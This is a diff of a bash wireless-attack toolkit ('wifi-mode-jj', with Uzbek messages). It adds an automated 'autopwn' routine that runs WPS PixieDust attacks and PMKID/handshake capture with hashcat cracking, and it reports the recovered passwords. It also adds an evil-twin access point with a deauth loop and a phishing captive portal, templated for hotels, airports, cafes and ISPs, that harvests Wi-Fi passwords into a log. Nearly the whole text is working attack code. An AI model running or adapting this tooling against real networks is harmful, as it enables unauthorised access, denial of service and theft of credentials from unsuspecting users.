+    hcxpcapngtool -o "$hash" "$pcap" >/dev/null 2>&1 || true
+    fperm "$hash"
+    [[ -s $hash ]] || die "no PMKID/EAPOL hash found in $pcap"
+    ok "$(wc -l < "$hash" | tr -d ' ') hash(es) written → $hash"
+    (( nocrack )) && { note "crack later: $PROG crack -H '$hash' -w <wordlist>"; return 0; }
+  fi
+
+  run_crack "$hash" "$wl"
+}
+
+# ---------- report: consolidated Markdown report from captures ----------
+
+do_report() {
+  while (( $# )); do
+    case $1 in
+      -h|--help) echo "report — barcha natijalardan bitta Markdown hisobot yig'adi"; return 0 ;;
+      *) die "report: unknown argument '$1'" ;;
+    esac
+  done
+  ensure_out
+  local py=python3; [[ -x /usr/bin/python3 ]] && py=/usr/bin/python3
+  "$py" "$V2_DIR/lib/report.py" --captures "$CAP_DIR"
+}
+
+# ---------- autopwn: scan -> WPS -> crack -> report ----------
+
+mac_vendor() {
+  local oui=${1//:/}; oui=${oui^^}; oui=${oui:0:6}
+  local v=""
+  if [[ -r /usr/share/nmap/nmap-mac-prefixes ]]; then
+    v=$(awk -v k="$oui" '$1==k{print $2; exit}' /usr/share/nmap/nmap-mac-prefixes)
+  fi
+  printf '%s' "${v:-?}"
+}
+
+do_autopwn() {
+  local req="" pat="" wps_secs=25 tries=2 crack_secs=90 wl="" use_wps=1 use_crack=1
+  while (( $# )); do
+    case $1 in
+      -i|--iface) req=$2; shift 2 ;;
+      -t|--wps-time) wps_secs=$2; shift 2 ;;
+      -r|--retries) tries=$2; shift 2 ;;
+      -T|--crack-time) crack_secs=$2; shift 2 ;;
+      -w|--wordlist) wl=$2; shift 2 ;;
+      --no-wps) use_wps=0; shift ;;
+      --no-crack) use_crack=0; shift ;;
+      -h|--help) echo "autopwn [pattern] [-t WPS_SECS] [-r TRIES] [-T CRACK_SECS] [-w WORDLIST] [--no-wps] [--no-crack]"; return 0 ;;
+      -*) die "autopwn: unknown flag $1" ;;
+      *) pat=$1; shift ;;
+    esac
+  done
+  [[ $tries =~ ^[0-9]+$ ]] && (( tries >= 1 )) || tries=1
+  need_root; resolve_iface "${req:-}"; ensure_out
+
+  prep_scan
+  local raw; raw=$(tmpfile)
+  iw dev "$IFACE" scan >"$raw" 2>/dev/null || true
+  local matches; matches=$(parse_iw "$raw" "$pat")
+  rm -f "$raw"
+  [[ -n $matches ]] || die "no APs found${pat:+ matching '$pat'}"
+
+  local -A R_SSID=() R_CH=() R_FREQ=() R_BAND=() R_VENDOR=() R_METHOD=() R_PIN=() R_PSK=() R_STATUS=()
+  local -a ORDER=()
+  local sig freq ch bssid ssid band
+  printf '\n%s--- nishonlar ---%s\n' "$c_b" "$c_0"
+  while IFS=$'\t' read -r sig freq ch bssid ssid; do
+    [[ -n $bssid ]] || continue
+    ORDER+=("$bssid")
+    R_SSID[$bssid]=$ssid; R_CH[$bssid]=$ch; R_FREQ[$bssid]=${freq%%.*}
+    if (( R_FREQ[$bssid] < 2500 )); then band=2.4; elif (( R_FREQ[$bssid] < 5950 )); then band=5; else band=6; fi
+    R_BAND[$bssid]=$band; R_VENDOR[$bssid]=$(mac_vendor "$bssid")
+    R_METHOD[$bssid]=""; R_PIN[$bssid]=""; R_PSK[$bssid]=""; R_STATUS[$bssid]="pending"
+    printf '  %-18s %-4s ch %-3s %-22s %s\n' "$bssid" "$band" "$ch" "${ssid:0:22}" "${R_VENDOR[$bssid]}"
+  done <<< "$matches"
+  local n_targets=${#ORDER[@]}
+  say "autopwn: $n_targets AP(s) — WPS $([[ $use_wps == 1 ]] && echo "on (${wps_secs}s × ${tries} urinish)" || echo off), crack $([[ $use_crack == 1 ]] && echo "on (${crack_secs}s yig'ish + hashcat)" || echo off)"
+
+  # ---------- 1) WPS ----------
+  if (( use_wps )); then
+    if have reaver; then
+      local wps_aps=""
+      if wps_scan "$pat"; then wps_aps=$WPS_APS; fi
+      if [[ -n $wps_aps ]]; then
+        local wbssid wch wsig wssid wman wmod
+        while IFS=$'\t' read -r wbssid wch wsig wssid wman wmod; do
+          [[ -n ${R_SSID[$wbssid]+x} ]] || continue
+          printf '\n%s[WPS] %s  %s  ch %s  [%s]%s\n' "$c_b" "$wssid" "$wbssid" "$wch" "$wmod" "$c_0"
+          if ! is_monitor; then do_monitor; fi
+          ip link set "$IFACE" up 2>/dev/null
+          local pin="" psk="" attempt=0 log="" m1=0 m3=0 pixfail=0 deauth=0 reason=""
+          while (( attempt < tries )); do
+            attempt=$((attempt+1))
+            log="$CAP_DIR/sessions/wps-${wssid//[^A-Za-z0-9._-]/_}-$(ts)-try${attempt}.log"
+            tune "$wch" quiet || { warn "cannot tune to ch $wch"; break; }
+            say "  probe $attempt/$tries — up to ${wps_secs}s"
+            wps_probe "$wbssid" "$wch" "$wps_secs" "$log"
+            pin=$(sed -n "s/.*WPS PIN: *'\\([^']*\\)'.*/\\1/p" "$log" | tail -1)
+            psk=$(sed -n "s/.*WPA PSK: *'\\([^']*\\)'.*/\\1/p" "$log" | tail -1)
+            if [[ -n $pin && -z $psk ]]; then
+              psk=$(wps_fetch_psk "$wbssid" "$wch" "$pin" "${log%.log}-psk.log")
+            fi
+            [[ -n $pin || -n $psk ]] && break
+            m1=$(grep -c 'Received M1 message' "$log" 2>/dev/null || true)
+            m3=$(grep -cE 'Received M[35] message' "$log" 2>/dev/null || true)
+            deauth=$(grep -c 'Received deauth request' "$log" 2>/dev/null || true)
+            pixfail=0; grep -q 'Pixiewps fail' "$log" 2>/dev/null && pixfail=1
+            if (( pixfail )); then reason="pixiewps failed (patched?)"; break
+            elif (( m1 > 0 && m3 > 0 )); then reason="PIN not recovered"; break
+            elif (( m1 > 0 )); then reason="M1 only (flaky TX)"
+            elif (( deauth > 0 )); then reason="AP deauths us"
+            else reason="no WPS response"; fi
+            if (( attempt < tries )); then note "  qayta urinish…"; sleep 1; fi
+          done
+          if [[ -n $pin || -n $psk ]]; then
+            R_METHOD[$wbssid]=wps; R_PIN[$wbssid]=$pin; R_PSK[$wbssid]=$psk; R_STATUS[$wbssid]="ok"
+            local res="$CAP_DIR/sessions/WPS-RESULT-$(ts).txt"
+            { echo "# $(date)  ssid=$wssid  bssid=$wbssid  ch=$wch  vendor=$wman $wmod"
+              echo "PIN: ${pin:-?}"; echo "PSK: ${psk:-?}"; } > "$res"; fperm "$res"
+            printf '  %s*** PAROL: %s ***%s  (PIN %s)\n' "$c_g" "${psk:-?}" "$c_0" "${pin:-?}"
+          else
+            R_STATUS[$wbssid]="WPS: ${reason}"
+            printf '  %sWPS topilmadi — %s%s\n' "$c_y" "$reason" "$c_0"
+          fi
+        done <<< "$wps_aps"
+      else
+        note "WPS yoqilgan AP topilmadi (yoki bu skan paytida ko'rinmadi)"
+      fi
+    else
+      warn "reaver o'rnatilmagan — WPS bosqichi o'tkazib yuborildi"
+    fi
+  fi
+
+  # ---------- 2) crack (PMKID/EAPOL + hashcat) ----------
+  local -a unsolved=()
+  for b in "${ORDER[@]}"; do [[ -z ${R_PSK[$b]} ]] && unsolved+=("$b"); done
+  if (( use_crack )) && (( ${#unsolved[@]} > 0 )); then
+    if ! have hcxdumptool || ! have hcxpcapngtool || ! have hashcat; then
+      warn "hcxdumptool / hcxtools / hashcat to'liq emas — crack bosqichi o'tkazib yuborildi"
+    else
+      local -a chans=()
+      for b in "${unsolved[@]}"; do
+        local cs; cs=$(freq_to_chanspec "${R_FREQ[$b]}") || continue
+        [[ " ${chans[*]} " == *" $cs "* ]] || chans+=("$cs")
+      done
+      if (( ${#chans[@]} == 0 )); then
+        warn "crack uchun kanal topilmadi"
+      else
+        local per=$crack_secs
+        if (( ${#chans[@]} > 1 )); then per=$(( crack_secs / ${#chans[@]} )); (( per < 8 )) && per=8; fi
+        say "crack: ${#unsolved[@]} tarmoq — kanallar: ${chans[*]}, har biriga ${per}s yig'ish"
+        snapshot; ensure_monitor
+        local -a pcaps=(); local i=0 pc chs2
+        for chs2 in "${chans[@]}"; do
+          i=$((i+1)); pc="$CAP_DIR/autopwn-$(ts)-$i-${chs2}.pcapng"
+          ip link set "$IFACE" up 2>/dev/null
+          if [[ -t 1 ]]; then
+            timeout --signal=INT --kill-after=5 "$per" hcxdumptool -i "$IFACE" -c "$chs2" -t 2 -w "$pc" --rds=4 >/dev/null 2>&1 || true
+          else
+            timeout --signal=INT --kill-after=5 "$per" hcxdumptool -i "$IFACE" -c "$chs2" -t 2 -w "$pc" >/dev/null 2>&1 || true
+          fi
+          fperm "$pc"; [[ -s $pc ]] && pcaps+=("$pc")
+        done
+        local hash="$CAP_DIR/pmkid-$(ts).22000"
+        if (( ${#pcaps[@]} > 0 )); then
+          hcxpcapngtool -o "$hash" "${pcaps[@]}" >/dev/null 2>&1 || true; fperm "$hash"
+        fi
+        if [[ -s $hash ]]; then
+          ok "$(wc -l < "$hash" | tr -d ' ') hash yig'ildi → $hash"
+          wl=$(resolve_wordlist "$wl") || exit 1
+          say "hashcat -m 22000 — lug'at: $wl"
+          hashcat -m 22000 "$hash" "$wl" --potfile-path "$POT" --status --status-timer=30 -w 3 2>&1 \
+            | grep -v 'Rusticl warning' | sed 's/^/    /'
+          fperm "$POT"
+          local show; show=$(hashcat -m 22000 "$hash" --potfile-path "$POT" --show --quiet 2>/dev/null)
+          if [[ -n $show ]]; then
+            local crackedfile="$CAP_DIR/sessions/cracked-$(ts).txt"
+            { echo "# autopwn $(date)"; echo "$show"; } > "$crackedfile"; fperm "$crackedfile"
+            local line essidhex essid plain macap bfmt
+            while IFS= read -r line; do
+              [[ -z $line ]] && continue
+              essidhex=$(awk -F'*' '{print $6}' <<< "$line"); essid=$(hex2str "$essidhex"); plain=${line##*:}
+              macap=$(awk -F'*' '{print $4}' <<< "$line")
+              bfmt=$(printf '%s' "$macap" | tr 'A-F' 'a-f' | sed 's/../&:/g; s/:$//')
+              if [[ -n ${R_SSID[$bfmt]+x} ]]; then
+                R_PSK[$bfmt]=$plain; R_METHOD[$bfmt]=crack; R_STATUS[$bfmt]="ok"
+                printf '  %s*** PAROL: %s ***%s  %s  (crack)\n' "$c_g" "$plain" "$c_0" "${R_SSID[$bfmt]}"
+              else
+                printf '  %s*** PAROL: %s ***%s  %s  (crack)\n' "$c_g" "$plain" "$c_0" "$essid"
+              fi
+            done <<< "$show"
+          else
+            warn "hashcat parol topa olmadi (lug'atda yo'q)"
+          fi
+        else
+          warn "yig'ilgan capture'da PMKID/EAPOL hash yo'q"
+        fi
+      fi
+    fi
+  fi
+
+  for b in "${ORDER[@]}"; do
+    if [[ -z ${R_PSK[$b]} ]]; then
+      if [[ ${R_STATUS[$b]} == pending ]]; then R_STATUS[$b]="topilmadi"
+      elif [[ ${R_STATUS[$b]} == WPS:* ]]; then R_STATUS[$b]="${R_STATUS[$b]} / crack topilmadi"; fi
+    fi
+  done
+
+  # ---------- 3) report ----------
+  local out="$CAP_DIR/report-$(ts).md"
+  {
+    echo "# wifi-mode-jj autopwn — $(date '+%Y-%m-%d %H:%M')"
+    echo
+    echo "| SSID | BSSID | Kanal | Band | Vendor | Usul | PIN | Parol | Holat |"
+    echo "|---|---|---|---|---|---|---|---|---|"
+    for b in "${ORDER[@]}"; do
+      printf '| %s | %s | %s | %s | %s | %s | %s | %s | %s |\n' \
+        "${R_SSID[$b]//|/\\|}" "$b" "${R_CH[$b]}" "${R_BAND[$b]}" "${R_VENDOR[$b]:--}" \
+        "${R_METHOD[$b]:--}" "${R_PIN[$b]:--}" "${R_PSK[$b]:--}" "${R_STATUS[$b]//|/\\|}"
+    done
+  } > "$out"; fperm "$out"
+  printf '\n%s=== XULOSA ===%s\n' "$c_b" "$c_0"
+  printf '%-20s %-5s %-18s %-12s %s\n' "SSID" "USUL" "PAROL" "PIN" "HOLAT"
+  for b in "${ORDER[@]}"; do
+    printf '%-20s %-5s %-18s %-12s %s\n' "${R_SSID[$b]:0:20}" "${R_METHOD[$b]:--}" "${R_PSK[$b]:--}" "${R_PIN[$b]:--}" "${R_STATUS[$b]}"
+  done
+  ok "hisobot: $out"
+}
+
+# ---------- twin: evil twin AP + captive portal ----------
+
+write_twin_portal() {  # $1 portal dir, $2 ssid, $3 template (default|hotel|airport|cafe|isp)
+  local dir=$1 ssid=$2 tpl=${3:-default}
+  local brand="__SSID__ Wi-Fi" head="Tarmoq yangilandi"
+  local text="<b>__SSID__</b> xavfsizligi yangilandi. Davom etish uchun Wi-Fi parolingizni qayta kiriting."
+  local accent="#22c55e" label="Wi-Fi paroli" btn="Ulanish" hint="__SSID__ · WPA2/WPA3"
+  case $tpl in
+    hotel) brand="Grand Hotel"; head="Mehmonxona Wi-Fi"
+           text="Hurmatli mehmon, <b>__SSID__</b> tarmog'idan foydalanish uchun xona / Wi-Fi parolingizni kiriting."
+           accent="#d4a017"; label="Xona / Wi-Fi paroli" ;;
+    airport) brand="Airport Free Wi-Fi"; head="Aeroport Wi-Fi"
+             text="Bepul internetga ulanish uchun <b>__SSID__</b> tarmoq parolini kiriting."
+             accent="#38bdf8" ;;
+    cafe) brand="Coffee House"; head="Kafe Wi-Fi"
+          text="<b>__SSID__</b> — bepul Wi-Fi. Davom etish uchun parolingizni kiriting."
+          accent="#f97316" ;;
+    isp) brand="Home Internet"; head="Provayder tarmog'i"
+         text="<b>__SSID__</b> tarmog'ingiz yangilandi. Internetni davom ettirish uchun parolingizni qayta kiriting."
+         accent="#3b82f6" ;;
+    default) ;;
+    *) warn "noma'lum shablon '$tpl' — default ishlatiladi" ;;
+  esac
+  mkdir -p "$dir"
+  cat > "$dir/index.html" <<'HTML'
+<!doctype html>
+<html lang="uz"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>__BRAND__ — __SSID__</title>
+<style>
+ :root{color-scheme:dark}
+ *{box-sizing:border-box}
+ body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+      font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;background:#0b1220;color:#e5e7eb}
+ .card{width:min(92vw,400px);background:#111a2e;border:1px solid #1f2a44;border-radius:18px;
+       padding:28px 24px;box-shadow:0 20px 60px rgba(0,0,0,.45)}
+ .badge{display:inline-block;font-size:12px;letter-spacing:.04em;text-transform:uppercase;
+        color:#cbd5e1;background:#1e293b;border:1px solid #334155;border-radius:999px;padding:4px 10px;margin-bottom:14px}
+ h1{font-size:20px;margin:0 0 8px}
+ p{margin:0 0 18px;color:#94a3b8;font-size:14px;line-height:1.5}
+ p b{color:#e5e7eb}
+ label{display:block;font-size:12px;color:#94a3b8;margin:0 0 6px}
+ input{width:100%;padding:13px 14px;border-radius:11px;border:1px solid #2a3856;background:#0b1220;
+       color:#e5e7eb;font-size:16px;outline:none}
+ input:focus{border-color:__ACCENT__;box-shadow:0 0 0 3px __ACCENT__33}
+ button{width:100%;margin-top:16px;padding:13px;border:0;border-radius:11px;background:__ACCENT__;color:#052e16;
+        font-weight:700;font-size:15px;cursor:pointer}
+ button:disabled{opacity:.6}
+ .ok{display:none;text-align:center;padding:12px 0 4px;color:__ACCENT__;font-weight:600}
+ .spinner{width:16px;height:16px;border:2px solid #052e1655;border-top-color:#052e16;border-radius:50%;
+          display:inline-block;vertical-align:-3px;margin-right:8px;animation:s .8s linear infinite}
+ @keyframes s{to{transform:rotate(360deg)}}
+ .hint{margin-top:14px;font-size:11px;color:#64748b;text-align:center}
+</style></head><body>
+<div class="card">
+ <div class="badge">__BRAND__</div>
+ <h1>__HEAD__</h1>
+ <p>__TEXT__</p>
+ <form id="f" autocomplete="off">
+  <label for="p">__LABEL__</label>
+  <input id="p" name="pass" type="password" inputmode="text" placeholder="Parolni kiriting" required minlength="4" autofocus>
+  <button id="b" type="submit">__BTN__</button>
+ </form>
+ <div id="ok" class="ok">Tasdiqlandi ✓</div>
+ <div class="hint">__HINT__</div>
+</div>
+<script>
+const f=document.getElementById('f'),b=document.getElementById('b'),ok=document.getElementById('ok');
+f.addEventListener('submit',async e=>{
+  e.preventDefault();
+  const pass=document.getElementById('p').value;
+  b.disabled=true;b.innerHTML='<span class="spinner"></span>Ulanmoqda…';
+  try{await fetch('/submit?ssid='+encodeURIComponent('__SSID__')+'&pass='+encodeURIComponent(pass),{cache:'no-store'});}catch(_){}
+  setTimeout(()=>{f.style.display='none';ok.style.display='block';},700);
+});
+</script>
+</body></html>
+HTML
+  /usr/bin/python3 - "$dir/index.html" "$ssid" "$brand" "$head" "$text" "$accent" "$label" "$btn" "$hint" <<'PY'
+import html, sys
+path, ssid, brand, head, text, accent, label, btn, hint = sys.argv[1:10]
+esc = html.escape(ssid)
+s = open(path, encoding="utf-8").read()
+vals = {"__BRAND__": brand, "__HEAD__": head, "__TEXT__": text, "__ACCENT__": accent,
+        "__LABEL__": label, "__BTN__": btn, "__HINT__": hint}
+for k, v in vals.items():
+    s = s.replace(k, v.replace("__SSID__", esc))
+s = s.replace("__SSID__", esc)
+open(path, "w", encoding="utf-8").write(s)
+PY
+}
+
+twin_teardown() {
+  (( TWIN_ACTIVE )) || return 0
+  TWIN_ACTIVE=0
+  local p
+  for p in "${TWIN_PIDS[@]:-}"; do [[ -n $p ]] && kill "$p" 2>/dev/null; done
+  TWIN_PIDS=()
+  case ${TWIN_NAT:-} in
+    nft)      have nft && nft delete table ip wifi_jj_twin 2>/dev/null ;;
+    iptables) have iptables && iptables -t nat -D PREROUTING -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null
+              have iptables && iptables -t nat -D PREROUTING -p tcp --dport 443 -j REDIRECT --to-ports 80 2>/dev/null
+              have iptables && iptables -t nat -D OUTPUT -p tcp -d 127.0.0.1 -j RETURN 2>/dev/null
+              have iptables && iptables -t nat -D OUTPUT -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null
+              have iptables && iptables -t nat -D OUTPUT -p tcp --dport 443 -j REDIRECT --to-ports 80 2>/dev/null ;;
+  esac
+  TWIN_NAT=""
+  local v=${IFACE%mon}mon
+  [[ -d /sys/class/net/$v ]] && iw dev "$v" del 2>/dev/null
+  [[ -n ${RUN:-} && -d $RUN ]] && rm -rf "$RUN" 2>/dev/null
+  return 0
+}
+
+twin_deauth_loop() {  # runs in a subshell
+  local bssid=$1 ch=$2
+  do_monitor >/dev/null 2>&1
+  while :; do
+    tune "$ch" quiet || { sleep 1; continue; }
+    [[ -n $bssid ]] && fire 8 "$bssid"
+    sleep 1
+  done
+}
+
+do_twin() {
+  local ssid="" ch=6 deauth_bg=0 req="" pat="" cl_psk="" bssid_opt="" tpl=default
+  while (( $# )); do
+    case $1 in
+      -s|--ssid) ssid=$2; shift 2 ;;
+      -c|--channel) ch=$2; shift 2 ;;
+      -p|--wpa2|--psk) cl_psk=$2; shift 2 ;;
+      -b|--bssid) bssid_opt=$2; shift 2 ;;
+      -T|--template) tpl=$2; shift 2 ;;
+      -d|--deauth) deauth_bg=1; shift ;;
+      -i|--iface) req=$2; shift 2 ;;
+      -h|--help) echo "twin [pattern] [-s SSID] [-c CH] [-p WPA2_PSK] [-b BSSID] [-T TEMPLATE] [-d] [-i iface]  (TEMPLATE: default|hotel|airport|cafe|isp)"; return 0 ;;
+      -*) die "twin: unknown flag $1" ;;
+      *) pat=$1; shift ;;
+    esac
+  done
+  if [[ -n $cl_psk && ( ${#cl_psk} -lt 8 || ${#cl_psk} -gt 63 ) ]]; then
+    die "WPA2 parol 8-63 belgi bo'lishi kerak"
+  fi
+  need_root; resolve_iface "${req:-}"; ensure_out
+  have hostapd || die "hostapd is required (pacman -S hostapd)"
+  have dnsmasq || die "dnsmasq is required (pacman -S dnsmasq)"
+  have python3 || die "python3 is required"
+  prep_scan
+
+  local target_bssid="" fch="" ch_from_scan=0
+  if [[ -z $ssid ]]; then
+    pick_targets "$pat" || die "no target AP to clone"
+    local first; first=$(printf '%s\n' "$SEL" | head -1)
+    ssid=$(printf '%s\n' "$first" | cut -f5)
+    fch=$(printf '%s\n' "$first" | cut -f2)
+    target_bssid=$(printf '%s\n' "$first" | cut -f4)
+    ch_from_scan=1
+  elif [[ $deauth_bg == 1 ]]; then
+    # resolve BSSID/channel of the named SSID so the deauth is directed
+    local raw; raw=$(tmpfile)
+    iw dev "$IFACE" scan >"$raw" 2>/dev/null || true
+    local row; row=$(parse_iw "$raw" "$ssid" | head -1)
+    rm -f "$raw"
+    if [[ -n $row ]]; then
+      target_bssid=$(printf '%s\n' "$row" | cut -f4)
+      fch=$(printf '%s\n' "$row" | cut -f2)
+      ch_from_scan=1
+    fi
+  fi
+  if (( ch_from_scan )) && [[ -n $fch ]]; then
+    local cn; cn=$(chan_of "$fch")
+    if [[ $cn -ge 1 && $cn -le 13 ]]; then ch=$cn
+    else warn "target is on ${cn/0/} GHz (ch $cn) — hostapd will serve on 2.4 GHz ch $ch instead"; fi
+  fi
+  [[ -n $ssid && $ssid != "<hidden>" ]] || die "SSID is empty or hidden — pass -s 'SSID'"
+  [[ $ch =~ ^[0-9]+$ ]] || die "bad channel: $ch"
+  (( ch >= 1 && ch <= 13 )) || die "twin needs a 2.4 GHz channel (1-13), got $ch"
+
+  RUN=$(mktemp -d -t wifi-mode-jj-twin.XXXXXX) || die "cannot create run dir"
+  local run=$RUN pdir=$RUN/portal
+  write_twin_portal "$pdir" "$ssid" "$tpl"
+
+  local ap_bssid=$bssid_opt
+  if [[ -z $ap_bssid && -n $cl_psk && -n $target_bssid ]]; then ap_bssid=$target_bssid; fi
+  if [[ -n $ap_bssid && ! $ap_bssid =~ ^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$ ]]; then
+    TWIN_ACTIVE=1; twin_teardown; die "noto'g'ri BSSID: $ap_bssid (aa:bb:cc:dd:ee:ff ko'rinishida)"
+  fi
+
+  cat > "$run/hostapd.conf" <<EOF
+interface=$IFACE
+driver=nl80211
+ssid=$ssid
+hw_mode=g
+channel=$ch
+auth_algs=1
+ignore_broadcast_ssid=0
+ieee80211n=1
+wmm_enabled=1
+ap_max_inactivity=600
+EOF
+  if [[ -n $ap_bssid ]]; then echo "bssid=$ap_bssid" >> "$run/hostapd.conf"; fi
+  if [[ -n $cl_psk ]]; then
+    cat >> "$run/hostapd.conf" <<EOF
+wpa=2
+wpa_key_mgmt=WPA-PSK
+wpa_pairwise=CCMP
+rsn_pairwise=CCMP
+wpa_passphrase=$cl_psk
+EOF
+  else
+    echo "wpa=0" >> "$run/hostapd.conf"
+  fi
+  cat > "$run/dnsmasq.conf" <<EOF
+interface=$IFACE
+bind-interfaces
+dhcp-range=10.13.37.10,10.13.37.200,12h
+dhcp-option=3,10.13.37.1
+dhcp-option=6,10.13.37.1
+address=/#/10.13.37.1
+no-resolv
+log-queries
+log-facility=$run/dnsmasq.log
+EOF
+
+  snapshot
+  if [[ -d /sys/class/net/${IFACE}mon ]]; then iw dev "${IFACE}mon" del 2>/dev/null; fi
+  nm_present && { nmcli device set "$IFACE" managed no >/dev/null 2>&1; nmcli device disconnect "$IFACE" >/dev/null 2>&1; }
+  rfkill unblock wifi 2>/dev/null
+  ip link set "$IFACE" down 2>/dev/null
+  ip addr flush dev "$IFACE" 2>/dev/null
+  ip link set "$IFACE" up 2>/dev/null
+
+  hostapd -d "$run/hostapd.conf" >"$run/hostapd.log" 2>&1 &
+  local hpid=$!
+  TWIN_PIDS+=("$hpid")
+  sleep 1
+  if [[ $(cur_type) != AP ]] || ! grep -q 'AP-ENABLED' "$run/hostapd.log" 2>/dev/null; then
+    warn "hostapd did not start an AP on $IFACE:"
+    tail -6 "$run/hostapd.log" >&3
+    TWIN_ACTIVE=1; twin_teardown
+    die "evil twin failed (channel $ch may be busy/unsupported)"
+  fi
+  ip addr add 10.13.37.1/24 dev "$IFACE" 2>/dev/null || true
+
+  dnsmasq -k --conf-file="$run/dnsmasq.conf" >"$run/dnsmasq.out" 2>&1 &
+  TWIN_PIDS+=("$!")
+  sleep 0.4
+  if ! kill -0 "${TWIN_PIDS[1]}" 2>/dev/null; then
+    warn "dnsmasq failed:"; tail -5 "$run/dnsmasq.out" >&3
+  fi
+
+  python3 -m http.server 80 --bind 0.0.0.0 --directory "$pdir" >"$run/http.out" 2>&1 &
+  local http_pid=$!
+  TWIN_PIDS+=("$http_pid")
+  sleep 0.4
+  if ! kill -0 "$http_pid" 2>/dev/null; then
+    warn "portal server could not bind port 80 (is something else using it?):"
+    tail -3 "$run/http.out" >&3
+  fi
+
+  TWIN_NAT=""
+  if have nft && nft add table ip wifi_jj_twin 2>/dev/null; then
+    nft 'add chain ip wifi_jj_twin pre { type nat hook prerouting priority -100 ; }' 2>/dev/null
+    nft 'add rule ip wifi_jj_twin pre tcp dport 80 redirect to :80' 2>/dev/null
+    nft 'add rule ip wifi_jj_twin pre tcp dport 443 redirect to :80' 2>/dev/null
+    nft 'add chain ip wifi_jj_twin out { type nat hook output priority -100 ; }' 2>/dev/null
+    nft 'add rule ip wifi_jj_twin out ip daddr != 127.0.0.1 tcp dport 80 redirect to :80' 2>/dev/null
+    nft 'add rule ip wifi_jj_twin out ip daddr != 127.0.0.1 tcp dport 443 redirect to :80' 2>/dev/null
+    TWIN_NAT=nft
+  elif have iptables; then
+    iptables -t nat -A PREROUTING -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null
+    iptables -t nat -A PREROUTING -p tcp --dport 443 -j REDIRECT --to-ports 80 2>/dev/null
+    iptables -t nat -A OUTPUT -p tcp -d 127.0.0.1 -j RETURN 2>/dev/null
+    iptables -t nat -A OUTPUT -p tcp --dport 80 -j REDIRECT --to-ports 80 2>/dev/null
+    iptables -t nat -A OUTPUT -p tcp --dport 443 -j REDIRECT --to-ports 80 2>/dev/null
+    TWIN_NAT=iptables
+  else
+    warn "no nft/iptables — HTTPS capture relies on the phones' own captive-portal probe (HTTP 204), plain HTTP still works"
+  fi
+
+  local creds="$CAP_DIR/sessions/twin-$(ts).log"
+  : > "$creds"; fperm "$creds"
+  # the portal is a plain http.server: every submitted form shows up in its access log
+  ( tail -n 0 -F "$run/http.out" 2>/dev/null \
+    | grep --line-buffered '/submit' \
+    | while IFS= read -r l; do
+        msg=${l#* /submit?}; msg=${msg%% *}
+        printf '%s  CREDS%s %s\n' "$c_g" "$c_0" "$msg" >&3
+        printf '%s %s\n' "$(date '+%F %T')" "$msg" >> "$creds"; fperm "$creds"
+      done ) &
+  TWIN_PIDS+=("$!")
+  ( tail -n 0 -F "$run/dnsmasq.log" 2>/dev/null \
+    | grep --line-buffered -E 'query\[A\]|DHCPACK' \
+    | while IFS= read -r l; do
+        printf '%s   net%s %s\n' "$c_d" "$c_0" "${l#*dnsmasq*: }" >&3
+      done ) &
+  TWIN_PIDS+=("$!")
+
+  if (( deauth_bg )) && [[ -n $target_bssid ]]; then
+    ( twin_deauth_loop "$target_bssid" "$ch" ) &
+    TWIN_PIDS+=("$!")
+    note "background deauth on $target_bssid ch $ch via ${IFACE}mon vif"
+  elif (( deauth_bg )); then
+    note "no BSSID resolved for deauth ($ssid on another channel/band?) — AP is up without deauth"
+  fi
+
+  TWIN_ACTIVE=1
+  local sec="open (parolsiz)"
+  [[ -n $cl_psk ]] && sec="WPA2-PSK  parol: $cl_psk"
+  printf '\n%s=== EVIL TWIN "%s" ===%s\n' "$c_b" "$ssid" "$c_0"
+  printf '  AP       %s  ch %s  %s  (bssid %s)\n' "$IFACE" "$ch" "$sec" "${ap_bssid:-own}"
+  printf '  portal   http://10.13.37.1/   all DNS answers -> 10.13.37.1  (template: %s)\n' "$tpl"
+  printf '  creds    %s\n' "$creds"
+  if [[ -n $cl_psk ]]; then
+    printf '  %sWPA2 twin: klientlar parolni bilgani uchun o%sz-o%sz ulanadi; Ctrl-C to stop%s\n\n' "$c_y" "'" "'" "$c_0"
+  else
+    printf '  %sconnect a device to "%s" and open any site; Ctrl-C to stop%s\n\n' "$c_y" "$ssid" "$c_0"
+  fi
+
+  while kill -0 "$hpid" 2>/dev/null; do sleep 1; done
+  warn "hostapd exited — stopping"
+}
+
+
+menu() {
+  [[ -n $IFACE ]] || IFACE=$(detect_iface 2>/dev/null || true)
+  if [[ $(cur_type) == monitor ]]; then
+    warn "$IFACE is already in monitor mode (an earlier run left it there?) — '6' resets it"
+  fi
+  while :; do
+    printf '\n%s=== wifi-mode-jj ===%s\n' "$c_b" "$c_0"
+    printf '  1) scan for APs\n  2) monitor mode\n  3) back to managed/connect\n  4) deauth\n  5) status\n  6) reset (stuck card)\n  7) watch deauths\n  8) diag (RX+inject check)\n  9) clean temp files\n'
+    printf ' 10) radar (probe requests: who is around, hidden SSIDs)\n 11) beacon spam / SSID marquee\n 12) WPS PixieDust\n 13) PMKID / handshake capture + hashcat\n 14) evil twin + captive portal\n'
+    printf ' 15) clients (which device is connected to which AP)\n 16) clients --lan (device names on this network)\n 17) autopwn (WPS + crack + report)\n 18) report (all results in one file)\n  q) quit\n'
+    read -r -p "> " ch || exit 0
+    ch=${ch#sudo }; ch=${ch#sudo}   # tolerate muscle memory
+    [[ -n $ch ]] || continue
+    case $ch in
+      1) scan;;
+      2) do_monitor;;
+      3) do_managed;;
+      4) do_deauth;;
+      5) do_status;;
+      6) do_reset;;
+      7) do_watch;;
+      8) do_diag;;
+      9) do_clean;;
+      10) do_radar;;
+      11) do_beacon;;
+      12) do_wps;;
+      13) do_crack;;
+      14) do_twin;;
+      15) do_clients;;
+      16) do_clients --lan;;
+      17) do_autopwn;;
+      18) do_report;;
+      q|Q) exit 0;;
+      *) warn "1-18 or q";;
+    esac
+    printf '\n%s-- enter to continue --%s' "$c_d" "$c_0"; read -r _ || true
+  done
+}
+
+usage() {
+  cat <<EOF
+wifi-mode-jj — adapter mode, AP scan, deauth + v2 tools (radar, beacon, WPS, crack, twin)
+
+ core (same as wifi-mode)
+  wifi-mode-jj                 interactive menu
+  wifi-mode-jj status          show adapter/mode/channel/driver
